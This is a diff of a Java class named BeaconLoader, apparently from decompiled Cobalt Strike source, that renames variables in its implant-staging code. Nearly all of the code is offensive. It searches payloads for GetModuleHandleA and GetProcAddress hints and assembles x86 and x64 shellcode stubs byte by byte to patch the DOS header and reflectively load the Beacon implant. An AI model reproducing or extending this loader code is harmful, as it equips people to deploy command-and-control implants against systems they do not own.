@@ -7,19 +7,19 @@ import common.CommonUtils;
 import common.Packer;
 
 public class BeaconLoader {
-    public static boolean hasLoaderHint(AggressorClient var0, byte[] var1, String var2) {
-        return DataUtils.getProfile(var0.getData()).option(".stage.smartinject") && hasLoaderHintX(var1, var2);
+    public static boolean hasLoaderHint(AggressorClient aggressorClient, byte[] var1, String var2) {
+        return DataUtils.getProfile(aggressorClient.getData()).option(".stage.smartinject") && hasLoaderHintX(var1, var2);
     }
 
     public static boolean hasLoaderHintX(byte[] var0, String var1) {
         return var0.length > 4096 && getLoaderHint(var0, var1, "GetModuleHandleA") >= 0 && getLoaderHint(var0, var1, "GetProcAddress") >= 0;
     }
 
-    public static int getLoaderHint(byte[] var0, String var1, String var2) {
-        AssertUtils.TestSetValue(var1, "x86, x64");
+    public static int getLoaderHint(byte[] var0, String arch, String var2) {
+        AssertUtils.TestSetValue(arch, "x86, x64");
         AssertUtils.TestSetValue(var2, "GetProcAddress, GetModuleHandleA");
         int var3 = -1;
-        if ("x86".equals(var1)) {
+        if ("x86".equals(arch)) {
             if ("GetModuleHandleA".equals(var2)) {
                 var3 = CommonUtils.indexOf(var0, CommonUtils.toBytes("ÔAAAA"), 1024, var0.length) + 1;
                 if (var3 == 0) {
@@ -31,7 +31,7 @@ public class BeaconLoader {
                     var3 = CommonUtils.indexOf(var0, CommonUtils.toBytes("KvWq"), 1024, var0.length);
                 }
             }
-        } else if ("x64".equals(var1)) {
+        } else if ("x64".equals(arch)) {
             if ("GetModuleHandleA".equals(var2)) {
                 var3 = CommonUtils.indexOf(var0, CommonUtils.toBytes("AAAAAAAA"), 1024, var0.length);
                 if (var3 < 0) {
@@ -53,36 +53,36 @@ public class BeaconLoader {
     }
 
     public static byte[] getDOSHeaderPatchX86(byte[] var0, int var1, int var2) {
-        Packer var3 = new Packer();
-        var3.little();
-        var3.append(var0);
-        var3.addByte(232);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(91);
-        var3.addByte(137);
-        var3.addByte(223);
-        var3.addByte(85);
-        var3.addByte(137);
-        var3.addByte(229);
-        var3.addByte(129);
-        var3.addByte(195);
-        var3.addInt(var1 - (5 + var0.length));
-        var3.addByte(255);
-        var3.addByte(211);
-        var3.addByte(104);
-        var3.addInt(var2);
-        var3.addByte(104);
-        var3.addByte(4);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(87);
-        var3.addByte(255);
-        var3.addByte(208);
-        return var3.getBytes();
+        Packer packer = new Packer();
+        packer.little();
+        packer.append(var0);
+        packer.addByte(232);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(91);
+        packer.addByte(137);
+        packer.addByte(223);
+        packer.addByte(85);
+        packer.addByte(137);
+        packer.addByte(229);
+        packer.addByte(129);
+        packer.addByte(195);
+        packer.addInt(var1 - (5 + var0.length));
+        packer.addByte(255);
+        packer.addByte(211);
+        packer.addByte(104);
+        packer.addInt(var2);
+        packer.addByte(104);
+        packer.addByte(4);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(87);
+        packer.addByte(255);
+        packer.addByte(208);
+        return packer.getBytes();
     }
 
     public static byte[] getDOSHeaderPatchX64(byte[] var0, int var1) {
@@ -90,47 +90,47 @@ public class BeaconLoader {
     }
 
     public static byte[] getDOSHeaderPatchX64(byte[] var0, int var1, int var2) {
-        Packer var3 = new Packer();
-        var3.little();
-        var3.append(var0);
-        var3.addByte(85);
-        var3.addByte(72);
-        var3.addByte(137);
-        var3.addByte(229);
-        var3.addByte(72);
-        var3.addByte(129);
-        var3.addByte(236);
-        var3.addByte(32);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(72);
-        var3.addByte(141);
-        var3.addByte(29);
-        var3.addInt(-18 - var0.length);
-        var3.addByte(72);
-        var3.addByte(137);
-        var3.addByte(223);
-        var3.addByte(72);
-        var3.addByte(129);
-        var3.addByte(195);
-        var3.addInt(var1);
-        var3.addByte(255);
-        var3.addByte(211);
-        var3.addByte(65);
-        var3.addByte(184);
-        var3.addInt(var2);
-        var3.addByte(104);
-        var3.addByte(4);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(0);
-        var3.addByte(90);
-        var3.addByte(72);
-        var3.addByte(137);
-        var3.addByte(249);
-        var3.addByte(255);
-        var3.addByte(208);
-        return var3.getBytes();
+        Packer packer = new Packer();
+        packer.little();
+        packer.append(var0);
+        packer.addByte(85);
+        packer.addByte(72);
+        packer.addByte(137);
+        packer.addByte(229);
+        packer.addByte(72);
+        packer.addByte(129);
+        packer.addByte(236);
+        packer.addByte(32);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(72);
+        packer.addByte(141);
+        packer.addByte(29);
+        packer.addInt(-18 - var0.length);
+        packer.addByte(72);
+        packer.addByte(137);
+        packer.addByte(223);
+        packer.addByte(72);
+        packer.addByte(129);
+        packer.addByte(195);
+        packer.addInt(var1);
+        packer.addByte(255);
+        packer.addByte(211);
+        packer.addByte(65);
+        packer.addByte(184);
+        packer.addInt(var2);
+        packer.addByte(104);
+        packer.addByte(4);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(0);
+        packer.addByte(90);
+        packer.addByte(72);
+        packer.addByte(137);
+        packer.addByte(249);
+        packer.addByte(255);
+        packer.addByte(208);
+        return packer.getBytes();
     }
 }
